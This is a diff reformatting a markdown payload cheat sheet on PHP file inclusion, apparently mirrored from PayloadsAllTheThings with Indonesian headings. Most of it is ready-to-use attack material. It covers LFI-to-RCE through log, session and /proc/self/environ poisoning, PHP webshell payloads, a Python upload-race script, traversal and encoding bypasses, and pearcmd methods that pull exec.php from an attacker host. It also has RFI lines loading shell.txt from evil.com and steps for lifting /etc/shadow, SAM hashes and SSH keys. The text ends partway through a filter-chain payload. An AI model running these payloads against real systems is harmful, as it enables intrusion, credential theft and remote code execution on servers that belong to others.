@@ -1,98 +1,84 @@
 # File Inclusion
 
-Source page: https://hexbrainai.com/payloads/File%20Inclusion
+---
 
-## LFI-to-RCE
+> Kategori: **Runtime & File Handling** · Total Bab: **41** · Sumber: https://hexbrainai.com/payloads/File%20Inclusion
+
+---
+
+## 1. LFI-to-RCE
 
 > LFI (Local File Inclusion) is a vulnerability that occurs when a web application includes files from the local file system, often due to insecure handling of user input. If an attacker can control the file path, they can potentially include sensitive or dangerous files such as system files (/etc/passwd), configuration files, or even malicious files that could lead to Remote Code Execution (RCE).
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce
 
-## LFI to RCE via /proc//fd
+---
+
+## 2. LFI to RCE via /proc//fd
 
 1. Upload a lot of shells (for example : 100)
-2. Include /proc/$PID/fd/$FD where $PID is the PID of the process and $FD the filedescriptor. Both of them can be bruteforced.
+2. Include `/proc/$PID/fd/$FD` where `$PID` is the PID of the process and `$FD` the filedescriptor. Both of them can be bruteforced.
 
-ps1
-Copy
-
-```
+```shell
 http://example.com/index.php?page=/proc/$PID/fd/$FD
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-procfd
 
-## LFI to RCE via /proc/self/environ
+---
 
-Like a log file, send the payload in the
-User-Agent
-header, it will be reflected inside the
-/proc/self/environ
-file
+## 3. LFI to RCE via /proc/self/environ
 
-powershell
-2 lines
-Copy
+Like a log file, send the payload in the `User-Agent` header, it will be reflected inside the `/proc/self/environ` file
 
-```
+```http
 GET vulnerable.php?filename=../../../proc/self/environ HTTP/1.1
 User-Agent: <?=phpinfo(); ?>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-procselfenviron
 
-## LFI to RCE via iconv
+---
 
-Use the iconv wrapper to trigger an OOB in the glibc (CVE-2024-2961), then use your LFI to read the memory regions from
-/proc/self/maps
-and to download the glibc binary. Finally you get the RCE by exploiting the
-zend_mm_heap
-structure to call a
-free()
-that have been remapped to
-system
-using
-custom_heap._free
-.
+## 4. LFI to RCE via iconv
 
-Requirements
-:
+Use the iconv wrapper to trigger an OOB in the glibc (CVE-2024-2961), then use your LFI to read the memory regions from `/proc/self/maps` and to download the glibc binary. Finally you get the RCE by exploiting the `zend_mm_heap` structure to call a `free()` that have been remapped to `system` using `custom_heap._free`.
+
+**Requirements**:
 
 - PHP 7.0.0 (2015) to 8.3.7 (2024)
-- GNU C Library ( glibc ) <= 2.39
-- Access to convert.iconv , zlib.inflate , dechunk filters
+- GNU C Library (`glibc`) <= 2.39
+- Access to `convert.iconv`, `zlib.inflate`, `dechunk` filters
 
-Exploit
-:
+**Exploit**:
 
-- ambionics/cnext-exploits
+- [ambionics/cnext-exploits](https://github.com/ambionics/cnext-exploits/tree/main)
 
-Sources:
+**Referensi:**
 - https://github.com/ambionics/cnext-exploits/tree/main
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-iconv
 
-## LFI to RCE via upload
+---
 
-If you can upload a file, just inject the shell payload in it (e.g :
-<?php system($_GET['c']); ?>
-).
+## 5. LFI to RCE via upload
 
-powershell
-Copy
+If you can upload a file, just inject the shell payload in it (e.g : `<?php system($_GET['c']); ?>` ).
 
-```
+```powershell
 http://example.com/index.php?page=path/to/uploaded/file.png
 ```
 
 In order to keep the file readable it is best to inject into the metadata for the pictures/doc/pdf
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-upload
 
-## LFI to RCE via upload (race)
+---
+
+## 6. LFI to RCE via upload (race)
 
 - Upload a file and trigger a self-inclusion.
 - Repeat the upload a shitload of time to:
@@ -101,11 +87,7 @@ Sources:
 - Bruteforce the inclusion of /tmp/[0-9a-zA-Z]{6}
 - Enjoy our shell.
 
-python
-19 lines
-Copy
-
-```
+```python
 import itertools
 import requests
 import sys
@@ -127,66 +109,46 @@ for fname in itertools.combinations(string.ascii_letters + string.digits, 6):
 print('[x] Something went wrong, please try again')
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-upload-race
 
-## LFI to RCE via upload (FindFirstFile)
+---
+
+## 7. LFI to RCE via upload (FindFirstFile)
 
 :warning: Only works on Windows
 
-FindFirstFile
-allows using masks (
-<<
-as
-*
-and
->
-as
-?
-) in LFI paths on Windows. A mask is essentially a search pattern that can include wildcard characters, allowing users or developers to search for files or directories based on partial names or types. In the context of FindFirstFile, masks are used to filter and match the names of files or directories.
+`FindFirstFile` allows using masks (`<<` as `*` and `>` as `?`) in LFI paths on Windows. A mask is essentially a search pattern that can include wildcard characters, allowing users or developers to search for files or directories based on partial names or types. In the context of FindFirstFile, masks are used to filter and match the names of files or directories.
 
-- * / << : Represents any sequence of characters.
-- ? / > : Represents any single character.
+- `*`/`<<` : Represents any sequence of characters.
+- `?`/`>` : Represents any single character.
 
-Upload a file, it should be stored in the temp folder
-C:\Windows\Temp\
-with a generated name like
-php[A-F0-9]{4}.tmp
-.
-Then either bruteforce the 65536 filenames or use a wildcard character like:
-http://site/vuln.php?inc=c:\windows\temp\php<<
+Upload a file, it should be stored in the temp folder `C:\Windows\Temp\` with a generated name like `php[A-F0-9]{4}.tmp`. Then either bruteforce the 65536 filenames or use a wildcard character like: `http://site/vuln.php?inc=c:\windows\temp\php<<`
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-upload-findfirstfile
 
-## LFI to RCE via phpinfo()
+---
 
-PHPinfo() displays the content of any variables such as
-$_GET
-,
-$_POST
-and
-$_FILES
-.
+## 8. LFI to RCE via phpinfo()
+
+PHPinfo() displays the content of any variables such as **$_GET**, **$_POST** and **$_FILES**.
 
 > By making multiple upload posts to the PHPInfo script, and carefully controlling the reads, it is possible to retrieve the name of the temporary file and make a request to the LFI script specifying the temporary file name.
 
-Use the script
-phpInfoLFI.py
+Use the script [phpInfoLFI.py](https://www.insomniasec.com/downloads/publications/phpinfolfi.py)
 
-Sources:
+**Referensi:**
 - https://www.insomniasec.com/downloads/publications/phpinfolfi.py
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-phpinfo
 
-## LFI to RCE via controlled log file
+---
+
+## 9. LFI to RCE via controlled log file
 
 Just append your PHP code into the log file by doing a request to the service (Apache, SSH..) and include the log file.
 
-powershell
-12 lines
-Copy
-
-```
+```powershell
 http://example.com/index.php?page=/var/log/apache/access.log
 http://example.com/index.php?page=/var/log/apache/error.log
 http://example.com/index.php?page=/var/log/apache2/access.log
@@ -201,45 +163,35 @@ http://example.com/index.php?page=/usr/local/apache/log/error_log
 http://example.com/index.php?page=/usr/local/apache2/log/error_log
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-controlled-log-file
 
-## LFI to RCE via controlled log file > RCE via SSH
+---
 
-Try to ssh into the box with a PHP code as username
-<?php system($_GET["cmd"]);?>
-.
+## 10. LFI to RCE via controlled log file > RCE via SSH
 
-powershell
-Copy
+Try to ssh into the box with a PHP code as username `<?php system($_GET["cmd"]);?>`.
 
-```
+```powershell
 ssh <?php system($_GET["cmd"]);?>@10.10.10.10
 ```
 
 Then include the SSH log files inside the Web Application.
 
-powershell
-Copy
-
-```
+```powershell
 http://example.com/index.php?page=/var/log/auth.log&cmd=id
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#rce-via-ssh
 
-## LFI to RCE via controlled log file > RCE via Mail
+---
 
-First send an email using the open SMTP then include the log file located at
-http://example.com/index.php?page=/var/log/mail
-.
+## 11. LFI to RCE via controlled log file > RCE via Mail
 
-powershell
-16 lines
-Copy
+First send an email using the open SMTP then include the log file located at `http://example.com/index.php?page=/var/log/mail`.
 
-```
+```powershell
 root@kali:~# telnet 10.10.10.10. 25
 Trying 10.10.10.10....
 Connected to 10.10.10.10..
@@ -247,7 +199,7 @@ Escape character is '^]'.
 220 straylight ESMTP Postfix (Debian/GNU)
 helo ok
 250 straylight
-mail from: [email protected]
+mail from: mail@example.com
 250 2.1.0 Ok
 rcpt to: root
 250 2.1.5 Ok
@@ -258,29 +210,22 @@ data2
 .
 ```
 
-In some cases you can also send the email with the
-mail
-command line.
+In some cases you can also send the email with the `mail` command line.
 
-powershell
-Copy
-
-```
-mail -s "<?php system($_GET['cmd']);?>" [email protected]. < /dev/null
+```powershell
+mail -s "<?php system($_GET['cmd']);?>" www-data@10.10.10.10. < /dev/null
 ```
 
-Sources:
-- https://hexbrainai.com/cdn-cgi/l/email-protection
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#rce-via-mail
 
-## LFI to RCE via controlled log file > RCE via Apache logs
+---
+
+## 12. LFI to RCE via controlled log file > RCE via Apache logs
 
 Poison the User-Agent in access logs:
 
-ps1
-Copy
-
-```
+```shell
 curl http://example.org/ -A "<?php system(\$_GET['cmd']);?>"
 ```
 
@@ -288,178 +233,154 @@ Note: The logs will escape double quotes so use single quotes for strings in the
 
 Then request the logs via the LFI and execute your command.
 
-ps1
-Copy
-
-```
+```shell
 curl http://example.org/test.php?page=/var/log/apache2/access.log&cmd=id
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#rce-via-apache-logs
 
-## LFI to RCE via PHP sessions
+---
+
+## 13. LFI to RCE via PHP sessions
 
 Check if the website use PHP Session (PHPSESSID)
 
-javascript
-2 lines
-Copy
-
-```
+```javascript
 Set-Cookie: PHPSESSID=i56kgbsq9rm8ndg3qbarhsbm27; path=/
 Set-Cookie: user=admin; expires=Mon, 13-Aug-2018 20:21:29 GMT; path=/; httponly
 ```
 
 In PHP these sessions are stored into /var/lib/php5/sess_[PHPSESSID] or /var/lib/php/sessions/sess_[PHPSESSID] files
 
-javascript
-2 lines
-Copy
-
-```
+```javascript
 /var/lib/php5/sess_i56kgbsq9rm8ndg3qbarhsbm27.
 user_ip|s:0:"";loggedin|s:0:"";lang|s:9:"en_us.php";win_lin|s:0:"";user|s:6:"admin";pass|s:6:"admin";
 ```
 
-Set the cookie to
-<?php system('cat /etc/passwd');?>
+Set the cookie to `<?php system('cat /etc/passwd');?>`
 
-powershell
-Copy
-
-```
+```powershell
 login=1&user=<?php system("cat /etc/passwd");?>&pass=password&lang=en_us.php
 ```
 
 Use the LFI to include the PHP session file
 
-powershell
-Copy
-
-```
+```powershell
 login=1&user=admin&pass=password&lang=/../../../../../../../../../var/lib/php5/sess_i56kgbsq9rm8ndg3qbarhsbm27
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-php-sessions
 
-## LFI to RCE via PHP PEARCMD
+---
 
-PEAR is a framework and distribution system for reusable PHP components. By default
-pearcmd.php
-is installed in every Docker PHP image from
-hub.docker.com
-in
-/usr/local/lib/php/pearcmd.php
-.
+## 14. LFI to RCE via PHP PEARCMD
 
-The file
-pearcmd.php
-uses
-$_SERVER['argv']
-to get its arguments. The directive
-register_argc_argv
-must be set to
-On
-in PHP configuration (
-php.ini
-) for this attack to work.
+PEAR is a framework and distribution system for reusable PHP components. By default `pearcmd.php` is installed in every Docker PHP image from [hub.docker.com](https://hub.docker.com/_/php) in `/usr/local/lib/php/pearcmd.php`.
 
-ini
-Copy
+The file `pearcmd.php` uses `$_SERVER['argv']` to get its arguments. The directive `register_argc_argv` must be set to `On` in PHP configuration (`php.ini`) for this attack to work.
 
-```
+```ini
 register_argc_argv = On
 ```
 
 There are this ways to exploit it.
 
-- Method 1 : config create ps1 2 lines Copy 1 2 /vuln.php?+config-create+/&file=/usr/local/lib/php/pearcmd.php&/<?=eval($_GET['cmd'])?>+/tmp/exec.php /vuln.php?file=/tmp/exec.php&cmd=phpinfo();die();
-- Method 2 : man_dir ps1 2 lines Copy 1 2 /vuln.php?file=/usr/local/lib/php/pearcmd.php&+-c+/tmp/exec.php+-d+man_dir=<?echo(system($_GET['c']));?>+-s+ /vuln.php?file=/tmp/exec.php&c=id The created configuration file contains the webshell. php 2 lines Copy 1 2 #PEAR_Config 0.9 a: 2 :{s: 10 : "__channels" ;a: 2 :{s: 12 : "pecl.php.net" ;a: 0 :{}s: 5 : "__uri" ;a: 0 :{}}s: 7 : "man_dir" ;s: 29 : "<?echo(system( $_GET ['c']));?>" ;}
-- Method 3 : download (need external network connection). ps1 2 lines Copy 1 2 /vuln.php?file=/usr/local/lib/php/pearcmd.php&+download+http://<ip>:<port>/exec.php /vuln.php?file=exec.php&c=id
-- Method 4 : install (need external network connection). Notice that exec.php locates at /tmp/pear/download/exec.php . ps1 2 lines Copy 1 2 /vuln.php?file=/usr/local/lib/php/pearcmd.php&+install+http://<ip>:<port>/exec.php /vuln.php?file=/tmp/pear/download/exec.php&c=id
+- **Method 1**: config create
+  ```shell
+  /vuln.php?+config-create+/&file=/usr/local/lib/php/pearcmd.php&/<?=eval($_GET['cmd'])?>+/tmp/exec.php
+  /vuln.php?file=/tmp/exec.php&cmd=phpinfo();die();
+  ```
+- **Method 2**: man_dir
+  ```shell
+  /vuln.php?file=/usr/local/lib/php/pearcmd.php&+-c+/tmp/exec.php+-d+man_dir=<?echo(system($_GET['c']));?>+-s+
+  /vuln.php?file=/tmp/exec.php&c=id
+  ```
 
-Sources:
+  The created configuration file contains the webshell.
+
+  ```php
+  #PEAR_Config 0.9
+  a:2:{s:10:"__channels";a:2:{s:12:"pecl.php.net";a:0:{}s:5:"__uri";a:0:{}}s:7:"man_dir";s:29:"<?echo(system($_GET['c']));?>";}
+  ```
+- **Method 3**: download (need external network connection).
+  ```shell
+  /vuln.php?file=/usr/local/lib/php/pearcmd.php&+download+http://<ip>:<port>/exec.php
+  /vuln.php?file=exec.php&c=id
+  ```
+- **Method 4**: install (need external network connection). Notice that `exec.php` locates at `/tmp/pear/download/exec.php`.
+  ```shell
+  /vuln.php?file=/usr/local/lib/php/pearcmd.php&+install+http://<ip>:<port>/exec.php
+  /vuln.php?file=/tmp/pear/download/exec.php&c=id
+  ```
+
+**Referensi:**
 - https://hub.docker.com/_/php
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-php-pearcmd
 
-## LFI to RCE via credentials files
+---
+
+## 15. LFI to RCE via credentials files
 
 This method require high privileges inside the application in order to read the sensitive files.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#lfi-to-rce-via-credentials-files
 
-## LFI to RCE via credentials files > Windows version
+---
 
-Extract
-sam
-and
-system
-files.
+## 16. LFI to RCE via credentials files > Windows version
 
-powershell
-2 lines
-Copy
+Extract `sam` and `system` files.
 
-```
+```powershell
 http://example.com/index.php?page=../../../../../../WINDOWS/repair/sam
 http://example.com/index.php?page=../../../../../../WINDOWS/repair/system
 ```
 
-Then extract hashes from these files
-samdump2 SYSTEM SAM > hashes.txt
-, and crack them with
-hashcat/john
-or replay them using the Pass The Hash technique.
+Then extract hashes from these files `samdump2 SYSTEM SAM > hashes.txt`, and crack them with `hashcat/john` or replay them using the Pass The Hash technique.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#windows-version
 
-## LFI to RCE via credentials files > Linux version
+---
 
-Extract
-/etc/shadow
-files.
+## 17. LFI to RCE via credentials files > Linux version
 
-powershell
-Copy
+Extract `/etc/shadow` files.
 
-```
+```powershell
 http://example.com/index.php?page=../../../../../../etc/shadow
 ```
 
 Then crack the hashes inside in order to login via SSH on the machine.
 
-Another way to gain SSH access to a Linux machine through LFI is by reading the private SSH key file:
-id_rsa
-.
-If SSH is active, check which user is being used in the machine by including the content of
-/etc/passwd
-and try to access
-/<HOME>/.ssh/id_rsa
-for every user with a home.
+Another way to gain SSH access to a Linux machine through LFI is by reading the private SSH key file: `id_rsa`. If SSH is active, check which user is being used in the machine by including the content of `/etc/passwd` and try to access `/<HOME>/.ssh/id_rsa` for every user with a home.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/LFI-to-RCE.md#linux-version
 
-## Overview
+---
+
+## 18. Overview
 
 > A File Inclusion Vulnerability refers to a type of security vulnerability in web applications, particularly prevalent in applications developed in PHP, where an attacker can include a file, usually exploiting a lack of proper input/output sanitization. This vulnerability can lead to a range of malicious activities, including code execution, data theft, and website defacement.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#file-inclusion
 
-## Tools
+---
 
-- P0cL4bs/Kadimus (archived on Oct 7, 2020) - kadimus is a tool to check and exploit lfi vulnerability.
-- D35m0nd142/LFISuite - Totally Automatic LFI Exploiter (+ Reverse Shell) and Scanner
-- kurobeats/fimap - fimap is a little python tool which can find, prepare, audit, exploit and even google automatically for local and remote file inclusion bugs in webapps.
-- lightos/Panoptic - Panoptic is an open source penetration testing tool that automates the process of search and retrieval of content for common log and config files through path traversal vulnerabilities.
-- hansmach1ne/LFImap - Local File Inclusion discovery and exploitation tool
+## 19. Tools
 
-Sources:
+- [P0cL4bs/Kadimus](https://github.com/P0cL4bs/Kadimus) (archived on Oct 7, 2020) - kadimus is a tool to check and exploit lfi vulnerability.
+- [D35m0nd142/LFISuite](https://github.com/D35m0nd142/LFISuite) - Totally Automatic LFI Exploiter (+ Reverse Shell) and Scanner
+- [kurobeats/fimap](https://github.com/kurobeats/fimap) - fimap is a little python tool which can find, prepare, audit, exploit and even google automatically for local and remote file inclusion bugs in webapps.
+- [lightos/Panoptic](https://github.com/lightos/Panoptic) - Panoptic is an open source penetration testing tool that automates the process of search and retrieval of content for common log and config files through path traversal vulnerabilities.
+- [hansmach1ne/LFImap](https://github.com/hansmach1ne/LFImap) - Local File Inclusion discovery and exploitation tool
+
+**Referensi:**
 - https://github.com/P0cL4bs/Kadimus
 - https://github.com/D35m0nd142/LFISuite
 - https://github.com/kurobeats/fimap
@@ -467,227 +388,180 @@ Sources:
 - https://github.com/hansmach1ne/LFImap
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#tools
 
-## Local File Inclusion
+---
 
-File Inclusion Vulnerability
-should be differentiated from
-Path Traversal
-. The Path Traversal vulnerability allows an attacker to access a file, usually exploiting a "reading" mechanism implemented in the target application, when the File Inclusion will lead to the execution of arbitrary code.
+## 20. Local File Inclusion
 
-Consider a PHP script that includes a file based on user input. If proper sanitization is not in place, an attacker could manipulate the
-page
-parameter to include local or remote files, leading to unauthorized access or code execution.
+**File Inclusion Vulnerability** should be differentiated from **Path Traversal**. The Path Traversal vulnerability allows an attacker to access a file, usually exploiting a "reading" mechanism implemented in the target application, when the File Inclusion will lead to the execution of arbitrary code.
 
-php
-4 lines
-Copy
+Consider a PHP script that includes a file based on user input. If proper sanitization is not in place, an attacker could manipulate the `page` parameter to include local or remote files, leading to unauthorized access or code execution.
 
-```
+```php
 <?php
 $file = $_GET['page'];
 include($file);
 ?>
 ```
 
-In the following examples we include the
-/etc/passwd
-file, check the
-Directory & Path Traversal
-chapter for more interesting files.
+In the following examples we include the `/etc/passwd` file, check the `Directory & Path Traversal` chapter for more interesting files.
 
-powershell
-Copy
-
-```
+```powershell
 http://example.com/index.php?page=../../../etc/passwd
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#local-file-inclusion
 
-## Local File Inclusion > Null Byte
+---
 
-:warning: In versions of PHP below 5.3.4 we can terminate with null byte (
-%00
-).
+## 21. Local File Inclusion > Null Byte
 
-powershell
-Copy
+:warning: In versions of PHP below 5.3.4 we can terminate with null byte (`%00`).
 
-```
+```powershell
 http://example.com/index.php?page=../../../etc/passwd%00
 ```
 
-Example
-: Joomla! Component Web TV 1.0 - CVE-2010-1470
+**Example**: Joomla! Component Web TV 1.0 - CVE-2010-1470
 
-ps1
-Copy
-
-```
+```shell
 {{BaseURL}}/index.php?option=com_webtv&controller=../../../../../../../../../../etc/passwd%00
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#null-byte
 
-## Local File Inclusion > Double Encoding
+---
 
-powershell
-2 lines
-Copy
+## 22. Local File Inclusion > Double Encoding
 
-```
+```powershell
 http://example.com/index.php?page=%252e%252e%252fetc%252fpasswd
 http://example.com/index.php?page=%252e%252e%252fetc%252fpasswd%00
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#double-encoding
 
-## Local File Inclusion > UTF-8 Encoding
+---
 
-powershell
-2 lines
-Copy
+## 23. Local File Inclusion > UTF-8 Encoding
 
-```
+```powershell
 http://example.com/index.php?page=%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
 http://example.com/index.php?page=%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd%00
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#utf-8-encoding
 
-## Local File Inclusion > Path Truncation
+---
 
-On most PHP installations a filename longer than
-4096
-bytes will be cut off so any excess chars will be thrown away.
+## 24. Local File Inclusion > Path Truncation
 
-powershell
-4 lines
-Copy
+On most PHP installations a filename longer than `4096` bytes will be cut off so any excess chars will be thrown away.
 
-```
+```powershell
 http://example.com/index.php?page=../../../etc/passwd............[ADD MORE]
 http://example.com/index.php?page=../../../etc/passwd\.\.\.\.\.\.[ADD MORE]
 http://example.com/index.php?page=../../../etc/passwd/./././././.[ADD MORE] 
 http://example.com/index.php?page=../../../[ADD MORE]../../../../etc/passwd
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#path-truncation
 
-## Local File Inclusion > Filter Bypass
+---
 
-powershell
-3 lines
-Copy
+## 25. Local File Inclusion > Filter Bypass
 
-```
+```powershell
 http://example.com/index.php?page=....//....//etc/passwd
 http://example.com/index.php?page=..///////..////..//////etc/passwd
 http://example.com/index.php?page=/%5C../%5C../%5C../%5C../%5C../%5C../%5C../%5C../%5C../%5C../%5C../etc/passwd
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#filter-bypass
 
-## Remote File Inclusion
+---
+
+## 26. Remote File Inclusion
 
 > Remote File Inclusion (RFI) is a type of vulnerability that occurs when an application includes a remote file, usually through user input, without properly validating or sanitizing the input.
 
-Remote File Inclusion doesn't work anymore on a default configuration since
-allow_url_include
-is now disabled since PHP 5.
+Remote File Inclusion doesn't work anymore on a default configuration since `allow_url_include` is now disabled since PHP 5.
 
-ini
-Copy
-
-```
+```ini
 allow_url_include = On
 ```
 
 Most of the filter bypasses from LFI section can be reused for RFI.
 
-powershell
-Copy
-
-```
+```powershell
 http://example.com/index.php?page=http://evil.com/shell.txt
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#remote-file-inclusion
 
-## Remote File Inclusion > Null Byte
+---
 
-powershell
-Copy
+## 27. Remote File Inclusion > Null Byte
 
-```
+```powershell
 http://example.com/index.php?page=http://evil.com/shell.txt%00
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#null-byte
 
-## Remote File Inclusion > Double Encoding
+---
 
-powershell
-Copy
+## 28. Remote File Inclusion > Double Encoding
 
-```
+```powershell
 http://example.com/index.php?page=http:%252f%252fevil.com%252fshell.txt
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#double-encoding
 
-## Remote File Inclusion > Bypass allow_url_include
+---
 
-When
-allow_url_include
-and
-allow_url_fopen
-are set to
-Off
-. It is still possible to include a remote file on Windows box using the
-smb
-protocol.
+## 29. Remote File Inclusion > Bypass allow_url_include
+
+When `allow_url_include` and `allow_url_fopen` are set to `Off`. It is still possible to include a remote file on Windows box using the `smb` protocol.
 
 1. Create a share open to everyone
-2. Write a PHP code inside a file : shell.php
-3. Include it http://example.com/index.php?page=\\10.0.0.1\share\shell.php
+2. Write a PHP code inside a file : `shell.php`
+3. Include it `http://example.com/index.php?page=\\10.0.0.1\share\shell.php`
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#bypass-allow_url_include
 
-## Wrappers
+---
+
+## 30. Wrappers
 
 A wrapper in the context of file inclusion vulnerabilities refers to the protocol or method used to access or include a file. Wrappers are often used in PHP or other server-side languages to extend how file inclusion functions, enabling the use of protocols like HTTP, FTP, and others in addition to the local filesystem.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Wrappers.md#inclusion-using-wrappers
 
-## Wrapper php://filter
+---
 
-The part "
-php://filter
-" is case insensitive
+## 31. Wrapper php://filter
+
+The part "`php://filter`" is case insensitive
 
 | Filter | Description |
 | --- | --- |
-| php://filter/read=string.rot13/resource=index.php | Display index.php as rot13 |
-| php://filter/convert.iconv.utf-8.utf-16/resource=index.php | Encode index.php from utf8 to utf16 |
-| php://filter/convert.base64-encode/resource=index.php | Display index.php as a base64 encoded string |
+| `php://filter/read=string.rot13/resource=index.php` | Display index.php as rot13 |
+| `php://filter/convert.iconv.utf-8.utf-16/resource=index.php` | Encode index.php from utf8 to utf16 |
+| `php://filter/convert.base64-encode/resource=index.php` | Display index.php as a base64 encoded string |
 
-powershell
-4 lines
-Copy
-
-```
+```powershell
 http://example.com/index.php?page=php://filter/read=string.rot13/resource=index.php
 http://example.com/index.php?page=php://filter/convert.iconv.utf-8.utf-16/resource=index.php
 http://example.com/index.php?page=php://filter/convert.base64-encode/resource=index.php
@@ -696,52 +570,42 @@ http://example.com/index.php?page=pHp://FilTer/convert.base64-encode/resource=in
 
 Wrappers can be chained with a compression wrapper for large files.
 
-powershell
-Copy
-
-```
+```powershell
 http://example.com/index.php?page=php://filter/zlib.deflate/convert.base64-encode/resource=/etc/passwd
 ```
 
-NOTE: Wrappers can be chained multiple times using
-|
-or
-/
-:
+NOTE: Wrappers can be chained multiple times using `|` or `/`:
 
-- Multiple base64 decodes: php://filter/convert.base64-decoder|convert.base64-decode|convert.base64-decode/resource=%s
-- deflate then base64encode (useful for limited character exfil): php://filter/zlib.deflate/convert.base64-encode/resource=/var/www/html/index.php
+- Multiple base64 decodes: `php://filter/convert.base64-decoder|convert.base64-decode|convert.base64-decode/resource=%s`
+- deflate then `base64encode` (useful for limited character exfil): `php://filter/zlib.deflate/convert.base64-encode/resource=/var/www/html/index.php`
 
-powershell
-2 lines
-Copy
-
-```
+```powershell
 ./kadimus -u "http://example.com/index.php?page=vuln" -S -f "index.php%00" -O index.php --parameter page 
 curl "http://example.com/index.php?page=php://filter/convert.base64-encode/resource=index.php" | base64 -d > index.php
 ```
 
-Also there is a way to turn the
-php://filter
-into a full RCE.
+Also there is a way to turn the `php://filter` into a full RCE.
 
-- synacktiv/php_filter_chain_generator - A CLI to generate PHP filters chain powershell 3 lines Copy 1 2 3 $ python3 php_filter_chain_generator.py --chain '<?php phpinfo();?>' [+] The following gadget chain will generate the following code : <?php phpinfo();?> (base64 value: PD9waHAgcGhwaW5mbygpOz8+) php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16|convert.iconv.UCS-2.UTF8|convert.iconv.L6.UTF8|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.ISO2022KR.UTF16|convert.iconv.L6.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.865.UTF16|convert.iconv.CP901.ISO6937|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSA_T500.UTF-32|convert.iconv.CP857.ISO-2022-JP-3|convert.iconv.ISO2022JP2.CP775|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM891.CSUNICODE|convert.iconv.ISO8859-14.ISO6937|convert.iconv.BIG-FIVE.UCS-4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.851.UTF-16|convert.iconv.L1.T.618BIT|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.